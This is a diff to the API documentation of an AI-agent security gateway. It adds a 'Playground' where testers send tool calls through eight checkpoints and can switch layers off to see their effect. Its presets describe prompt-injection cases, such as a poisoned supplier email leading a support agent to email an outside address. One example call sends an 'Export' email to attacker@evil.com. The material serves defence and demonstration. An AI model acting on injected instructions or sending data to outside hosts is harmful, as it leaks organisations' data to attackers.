@@ -385,3 +385,100 @@ Response `200`:
 
 ### `POST /v1/demo/reset`
 Body `{}`. Puts the whole system back to a clean demo state: deletes audit entries, approvals, policy versions, agents and tool pins, re-seeds the demo agents and policies, resets mock services, rate-limit windows and tampered descriptions. The new audit chain starts with an `admin.demo_reset` entry. Response `{"ok": true, "agents": 4}`. `409` while a protected run (or another reset) is in progress.
+
+---
+
+## 9. Playground (dev/test only)
+
+An interactive simulator for building trust: a manager or judge picks an agent,
+a tool and arguments, sends the call, and watches it pass or stop at each of
+the 8 checkpoints, with a plain-English explanation per checkpoint. Layers can
+be switched off to see what each one contributes. Mounted only in `dev`/`test`
+(like section 8), behind the optional admin token.
+
+**Where calls run (important for trust):**
+- All layers on (`layers` omitted or all `true`) → the **real gateway**, as the
+  chosen agent (no API key needed: the playground acts on the agent's behalf,
+  dev/test only). The call appears in live events, replay and approvals.
+- Any layer switched off → an **isolated throw-away gateway** with those layers
+  off (same as the red-team ablation and unprotected demo runs). The real
+  system is never weakened; nothing is written to the real audit log;
+  `session_id` is still returned so later calls in the same playground session
+  share the isolated state. Isolated sessions expire after 30 minutes idle.
+
+### `GET /v1/playground/catalog`
+Everything the playground form needs, in one call.
+```json
+{
+  "agents": [{"id": "support-bot", "name": "Support bot", "tier": "T2", "status": "active",
+              "allowed_tools": ["read_ticket", "reply_ticket", "list_emails", "read_email", "search_customers", "send_email"]}],
+  "tools": [{
+    "name": "send_email",
+    "description": "...",
+    "capabilities": ["external_comm"],
+    "parameters": [
+      {"name": "to", "type": "string_list", "required": true, "description": "Recipient email addresses"},
+      {"name": "subject", "type": "string", "required": true, "description": "..."},
+      {"name": "body", "type": "text", "required": true, "description": "..."}
+    ],
+    "example_arguments": {"to": ["customer@company.com"], "subject": "Your ticket", "body": "Hello ..."}
+  }],
+  "layers": [
+    {"key": "policy", "label": "Policy engine", "step": 3, "plain": "Checks the agent's rule book: which tools, which recipients, which amounts."}
+  ],
+  "checkpoints": [
+    {"step": 1, "name": "Authenticate", "plain": "Is this a real, registered agent? Checks its API key."}
+  ]
+}
+```
+- `parameters[].type`: `string` · `text` (multi-line) · `string_list` · `number` · `integer`.
+- `layers[].key` (fixed): `policy`, `dlp`, `injection`, `taint`, `approvals`, `breaker`, `tool_pins` (the gateway's `enable_*` toggles). Authentication and audit cannot be switched off.
+- `checkpoints`: the 8 fixed steps (same numbers/names as `Step`) with one plain-English sentence each.
+
+### `GET /v1/playground/presets`
+Real-life cases, one click each. Each preset is a short ordered list of calls (usually 1–3) so multi-step attacks (read poisoned content → try to leak) can be shown.
+```json
+[{
+  "id": "invoice-bank-change",
+  "title": "Fake supplier invoice asks to change bank details",
+  "category": "Business email compromise",
+  "owasp": "LLM01",
+  "real_world": "Attackers impersonate suppliers and ask finance to pay a new bank account; an AI assistant reading the inbox can be tricked into acting on it.",
+  "expected": "The poisoned email is flagged and the follow-up email to the outside address is blocked.",
+  "calls": [
+    {"agent_id": "support-bot", "tool": "read_email", "arguments": {"message_id": "msg-..."}, "note": "The agent reads the supplier email"},
+    {"agent_id": "support-bot", "tool": "send_email", "arguments": {"to": ["..."], "subject": "...", "body": "..."}, "note": "It tries to act on it"}
+  ]
+}]
+```
+`expected` describes the outcome with all layers on; the playground compares it with what actually happened.
+
+### `POST /v1/playground/call`
+```json
+{
+  "agent_id": "support-bot",
+  "tool": "send_email",
+  "arguments": {"to": ["attacker@evil.com"], "subject": "Export", "body": "..."},
+  "session_id": "pg-3f2a",          // optional; reuse to chain calls (taint, breaker, approvals)
+  "layers": {"dlp": false}           // optional; omitted keys = on
+}
+```
+Response `200`: the normal `ToolCallResponse` fields (`call_id` may be `null` for isolated runs, `session_id`, `decision`, `status`, `layer`, `reasons`, `result`, `injection_score`, `approval_id`, `steps`) plus:
+```json
+{
+  "isolated": false,
+  "disabled_layers": [],
+  "explanations": [
+    {"step": 3, "status": "fail", "plain": "Blocked: support-bot may only email company.com addresses, and evil.com is outside."}
+  ],
+  "summary": "Blocked at checkpoint 3 (Policy engine): the recipient is outside the allowed domains.",
+  "blocked_by_disabled_layer_would_be": null
+}
+```
+- `explanations`: one entry per step in `steps`, plain English for a non-technical audience, built from the step's real detail (never generic filler when the step failed).
+- `summary`: one sentence.
+- `blocked_by_disabled_layer_would_be`: when layers were off and the call went through, the `Layer` that **would** have stopped it with all layers on (computed with a dry evaluation, nothing executes twice), else `null`. Lets the UI say "With DLP on, this would have been blocked at checkpoint 4."
+- `404` unknown agent or tool; `422` invalid arguments (e.g. wrong type) with a readable `detail`; `409` if the agent is frozen is **not** an error: it is a normal `blocked` decision at checkpoint 2.
+
+### `POST /v1/playground/sessions/{session_id}/reset`
+Forget an isolated playground session (no-op for real-gateway sessions, whose history is the audit log). Response `{"ok": true}`.
